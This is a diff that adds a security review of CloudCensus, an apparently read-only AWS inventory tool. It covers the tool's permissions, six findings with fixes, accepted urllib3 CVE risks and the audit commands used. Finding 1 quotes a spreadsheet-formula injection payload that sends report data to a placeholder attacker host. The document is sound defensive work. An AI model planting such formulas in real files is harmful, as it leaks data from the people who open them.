@@ -1,0 +1,47 @@
+# CloudCensus security review
+
+Reviewed 2026-12-14 (CloudCensus code, `run.sh`, and every bundled third-party package).
+
+## What CloudCensus can and cannot do
+
+- **Read-only in AWS.** The code makes 52 AWS API calls. All but one are `Describe*`, `List*` or `Get*`. The exception, `iam:GenerateCredentialReport`, asks IAM to build its standard credentials report and doesn't change any configuration. It's included in AWS's own `SecurityAudit` policy. There are no create, put, update, delete, attach, tag, start, stop or invoke calls (checked by scanning the source code). `policies/cloudcensus-readonly.json` lists exactly these actions, so a role using it physically can't change anything.
+- **No secrets collected.** It doesn't read Lambda environment variables, EC2 user data, Secrets Manager or SSM parameter values, or access key secrets. It doesn't print or store credentials.
+- **No outbound traffic except AWS APIs**, over TLS with certificate verification on (boto3's default; it's never turned off).
+- **No shell execution, `eval`, `exec` or pickle**, and no downloads or installs at runtime.
+- **Writes only** to the output folder (`~/cloudcensus-output` by default). Files are created readable only by you (`umask 077`, so mode 600/700).
+
+## Findings and fixes
+
+| # | Severity | Finding | Fix |
+|---|---|---|---|
+| 1 | **High** | **Spreadsheet formula injection.** A tag, name or description starting with `=`, such as `=HYPERLINK("http://attacker/?d="&A1,"Click")`, became a live formula in the Excel report, and anything starting with `= + - @` did the same in the CSVs once opened in Excel. Anyone able to tag a resource could exfiltrate report data, or trigger DDE/commands, when the report was opened. | Every Excel cell is written as plain text (CloudCensus never writes formulas). CSV cells starting with `= + - @ TAB CR` are prefixed with `'`, following the OWASP guidance. A regression test plants malicious tags and checks for zero formulas. |
+| 2 | **Medium** | **Module shadowing from the launch folder.** `run.sh` used `python -m`, which imports from the current directory first. Starting it from a folder containing, say, `boto3/` or `zipfile.py` ran that code with your AWS credentials. | Python now runs with `-E` (ignores `PYTHON*` variables) and an explicit import path without the current directory; helper calls use `-I` (isolated). Tested with planted `boto3`, `openpyxl`, `cloudcensus`, `urllib3`, `zipfile` and `warnings` modules: none executed. |
+| 3 | **Medium** | **Vulnerable bundled urllib3 2.6.3** (CVE-2026-44431, CVE-2026-44432, CVE-2026-97687/8/9). On Python 3.9 it was also outside the range botocore supports. | Python 3.10+ now gets **urllib3 2.8.0** (no known CVEs). Python 3.9 gets 1.26.20; see the residual risk below. `run.sh` prefers 3.10+ whenever one is installed. |
+| 4 | Low | Report files were created with default permissions. | `umask 077`: reports are readable only by the user who ran the scan. |
+| 5 | Low | `PYTHONWARNINGS=ignore` hid all warnings, including security ones. | Only boto3's Python-3.9 deprecation notice is suppressed now. |
+| 6 | Info | shellcheck style warnings in `run.sh` (`ls \| grep`, unquoted variable). | Fixed; shellcheck is clean. |
+
+## Residual risk (accepted)
+
+**Python 3.9 + urllib3 1.26.20.** This only applies when CloudShell has no Python 3.10+ and no installed boto3. botocore only supports urllib3 1.26.x on Python 3.9, and that branch has unfixed CVEs. They don't apply to how CloudCensus uses it:
+- *Redirect / header-leak CVEs (CVE-2025-50181, CVE-2026-44431):* botocore calls urllib3 with `retries=Retry(False)`, so urllib3 never follows redirects.
+- *Decompression-bomb CVEs (CVE-2025-66418, CVE-2025-66471, CVE-2026-21441, CVE-2026-97688):* botocore calls with `decode_content=False`, so urllib3 never decompresses responses.
+- *Chunked-read memory CVE (CVE-2026-97689):* this needs a malicious server. CloudCensus only talks to AWS API endpoints over verified TLS.
+- *HTTPS-proxy TLS CVE (CVE-2026-97687):* this needs a separately configured HTTPS proxy, which CloudShell doesn't use.
+
+To remove even this, install a newer Python once in CloudShell (`sudo dnf install -y python3.11`). `run.sh` then uses it automatically, with urllib3 2.8.0.
+
+## How this was checked
+
+- `bandit -r cloudcensus`: no issues.
+- `shellcheck -S style run.sh`: clean.
+- `pip-audit` on every bundled package: no known vulnerabilities in the Python 3.10+ stack.
+- An AST scan of all boto3 calls, plus a scan of the IAM policy for non-read actions.
+- Manual review: input handling, file paths and names (sanitised), secrets, TLS, subprocess use.
+- Regression tests: `tests/test_scan.py::test_formula_injection_neutralised` and the shadowing test described above.
+
+Re-run the checks any time:
+```bash
+pip install bandit pip-audit
+bandit -r cloudcensus && pip-audit -r <(pip freeze) && pytest
+```
